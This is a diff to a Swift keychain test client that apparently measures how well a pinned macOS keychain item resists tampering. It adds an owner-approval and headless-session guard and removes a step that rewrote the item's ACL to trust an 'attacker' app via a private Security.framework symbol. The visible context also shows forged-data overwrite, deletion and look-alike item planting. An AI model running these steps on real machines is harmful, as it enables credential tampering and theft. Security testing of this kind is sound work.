@@ -7,6 +7,17 @@
 import Foundation
 import Security
 
+// Non-interactive guard (owner hold, 2026-11-17): refuse BEFORE any keychain call unless (1) the owner explicitly
+// approved a headless run and (2) this security session has no graphic access (no SecurityAgent window can appear:
+// a separate user over local SSH, or a disposable VM console-less session). A Terminal/GUI session is refused.
+do {
+    guard ProcessInfo.processInfo.environment["SA_KEYCHAIN_TEST_HEADLESS_APPROVED"] == "1" else {
+        print("{\"refused\":\"owner-approval-required\",\"detail\":\"set SA_KEYCHAIN_TEST_HEADLESS_APPROVED=1 only in an owner-approved headless session\"}"); exit(3) }
+    var sid = SecuritySessionId(); var attrs = SessionAttributeBits()
+    let st = SessionGetInfo(callerSecuritySession, &sid, &attrs)
+    guard st == errSecSuccess, !attrs.contains(.sessionHasGraphicAccess) else {
+        print("{\"refused\":\"graphic-session\",\"detail\":\"this session can show keychain prompts; run only in a headless session\"}"); exit(3) }
+}
 SecKeychainSetUserInteractionAllowed(false)
 let a = CommandLine.arguments
 guard a.count >= 3 else { print("{\"error\":\"usage\"}"); exit(2) }
@@ -33,39 +44,9 @@ do {
 rec("update_data", SecItemUpdate(base as CFDictionary, [kSecValueData as String: Data("{\"forged\":true}".utf8)] as CFDictionary))
 // 4. delete the pin item
 rec("delete_item", SecItemDelete(base as CFDictionary))
-// 5. rewrite the item ACL so that the attacker is trusted (without the keychain password)
-var itemRef: CFTypeRef?
-do { var q = base; q[kSecReturnRef as String] = true; rec("find_item_ref", SecItemCopyMatching(q as CFDictionary, &itemRef)) }
-if let item = itemRef {
-    var acc: SecAccess?
-    rec("copy_item_access", SecKeychainItemCopyAccess(item as! SecKeychainItem, &acc))
-    if let acc = acc {
-        var acls: CFArray?; SecAccessCopyACLList(acc, &acls)
-        var dump: [[String: Any]] = []
-        for acl in (acls as? [SecACL]) ?? [] {
-            var apps: CFArray?; var desc: CFString?; var sel = SecKeychainPromptSelector()
-            SecACLCopyContents(acl, &apps, &desc, &sel)
-            dump.append(["authorizations": (SecACLCopyAuthorizations(acl) as? [String]) ?? [], "trusted_apps": apps == nil ? "ANY" : "\((apps as? [Any])?.count ?? 0) app(s)", "prompt_selector": sel.rawValue])
-        }
-        out["item_acl"] = dump
-    }
-    var me: SecTrustedApplication?; SecTrustedApplicationCreateFromPath(nil, &me)
-    var mine: SecAccess?; SecAccessCreate("attacker" as CFString, [me!] as CFArray, &mine)
-    rec("set_item_access_without_password", SecKeychainItemSetAccess(item as! SecKeychainItem, mine!))
-    if !pw.isEmpty {
-        // the keychain password lets a caller rewrite an item's ACL without a prompt (legacy keychain API)
-        // not in the public headers; exported by Security.framework (what `security set-generic-password-partition-list` uses)
-        typealias SetWithPw = @convention(c) (SecKeychainItem, SecAccess, UInt32, UnsafeRawPointer) -> OSStatus
-        if let sym = dlsym(dlopen("/System/Library/Frameworks/Security.framework/Security", RTLD_NOW), "SecKeychainItemSetAccessWithPassword") {
-            let f = unsafeBitCast(sym, to: SetWithPw.self)
-            let st = pw.withCString { f(item as! SecKeychainItem, mine!, UInt32(pw.utf8.count), UnsafeRawPointer($0)) }
-            rec("set_item_access_with_keychain_password", st)
-        } else { out["set_item_access_with_keychain_password"] = "symbol-not-found" }
-        var q = base; q[kSecReturnData as String] = true; var r: CFTypeRef?
-        let st = SecItemCopyMatching(q as CFDictionary, &r); rec("read_data_after_acl_rewrite", st)
-        if st == errSecSuccess { out["read_data_after_acl_rewrite_bytes"] = (r as? Data)?.count ?? 0 }
-    }
-}
+// 5. (REMOVED 2026-11-17) Rewriting the item ACL (SecKeychainItemSetAccess / ...WithPassword) made securityd show a
+//    SecurityAgent prompt even with user interaction disabled: ACL-change authorization ignores that flag. No step in
+//    this client may call an ACL-changing API again. ACL strength is measured by read/update/delete outcomes only.
 // 6. plant a look-alike item (same service/account) next to the real one
 do {
     let q: [String: Any] = [kSecClass as String: kSecClassGenericPassword, kSecAttrService as String: SERVICE, kSecAttrAccount as String: account,
